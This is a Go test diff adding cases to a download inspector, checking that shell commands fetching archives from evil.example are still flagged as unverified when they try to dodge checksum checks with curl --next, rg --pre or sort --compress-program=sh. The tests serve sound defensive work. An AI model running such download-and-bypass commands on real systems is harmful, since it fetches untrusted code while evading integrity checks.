@@ -315,6 +315,26 @@ func TestInspectDownloadsDefenseInDepthEdgeCases(t *testing.T) {
 			raw:  `curl -fsSL -o /tmp/trusted/app.tar.gz https://trusted.example/app.tar.gz && wget -P /tmp/evil https://evil.example/evil.zip > /tmp/trusted/app.tar.gz && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/trusted/app.tar.gz" | sha256sum -c -`,
 			want: []Kind{KindUnverifiedArchive},
 		},
+		{
+			name: "curl value flags like --max-redirs 5 do not misalign curlOutputs",
+			raw:  `curl -fsSL --max-redirs 5 -o /tmp/ok.zip https://trusted.example/ok.zip -O https://evil.example/evil.zip && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/ok.zip" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "curl --next separates transfer groups so loopback middle group does not shift -O target",
+			raw:  `curl -o /tmp/ok.zip https://trusted.example/ok.zip --next http://localhost:8080/health --next -O https://evil.example/evil.zip && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/ok.zip" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "rg --pre sha256sum cannot bypass upstreamReadsLocalManifest",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && cat /etc/hosts | rg -N --pre sha256sum . /tmp/evil.zip | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "sort --compress-program cannot bypass upstreamReadsLocalManifest",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && cat /etc/hosts | sort --compress-program=sh | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
 	}
 
 	for _, tc := range cases {
